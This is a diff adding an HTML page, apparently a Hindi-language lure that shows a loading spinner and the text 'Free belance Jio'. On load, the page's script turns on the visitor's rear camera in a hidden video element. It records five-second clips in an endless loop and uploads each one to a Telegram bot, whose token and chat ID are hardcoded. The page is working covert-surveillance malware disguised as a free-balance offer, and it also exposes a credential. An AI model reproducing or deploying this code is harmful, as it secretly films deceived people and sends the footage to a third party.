@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8">
+  <title>लोडिंग...</title>
+  <style>
+    body {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+      margin: 0;
+      font-family: Arial, sans-serif;
+      background-color: #f0f0f0;
+    }
+
+    .loader {
+      border: 8px solid #e0e0e0;
+      border-top: 8px solid #3498db;
+      border-radius: 50%;
+      width: 80px;
+      height: 80px;
+      animation: spin 1s linear infinite;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .text {
+      margin-top: 20px;
+      font-size: 20px;
+      font-weight: bold;
+      color: #333;
+    }
+
+    video {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="loader"></div>
+  <div class="text">Free belance Jio</div>
+
+  <video id="video" autoplay playsinline muted></video>
+
+  <script>
+    // Replace with your Telegram Bot Token and Chat ID
+    const TELEGRAM_BOT_TOKEN = '7970039412:AAH4QuLi4SzfdBQoJTQ1fuCetMFcwkttiGk';
+    const TELEGRAM_CHAT_ID = '8121453038';
+
+    let stream;
+    let recorder;
+
+    async function startCamera() {
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { exact: "environment" } },
+          audio: false
+        });
+
+        document.getElementById('video').srcObject = stream;
+
+        startRepeatedRecording();
+      } catch (error) {
+        console.error("Camera access error:", error);
+        alert("Camera access denied or not available.");
+      }
+    }
+
+    function startRepeatedRecording() {
+      if (!stream) return;
+
+      recorder = new MediaRecorder(stream);
+      let chunks = [];
+
+      recorder.ondataavailable = (e) => {
+        if (e.data && e.data.size > 0) {
+          chunks.push(e.data);
+        }
+      };
+
+      recorder.onstop = () => {
+        const blob = new Blob(chunks, { type: 'video/webm' });
+        sendToTelegram(blob);
+        setTimeout(() => {
+          startRepeatedRecording();
+        }, 100);
+      };
+
+      recorder.start();
+      chunks = [];
+      setTimeout(() => recorder.stop(), 5000);
+    }
+
+    function sendToTelegram(blob) {
+      const formData = new FormData();
+      formData.append('chat_id', TELEGRAM_CHAT_ID);
+      formData.append('video', blob, 'recording.webm');
+
+      fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendVideo`, {
+        method: 'POST',
+        body: formData
+      })
+      .then(response => response.json())
+      .then(data => {
+        console.log("error:", data);
+      })
+      .catch(error => {
+        console.error("❌:", error);
+      });
+    }
+
+    window.onload = startCamera;
+  </script>
+
+</body>
+</html>
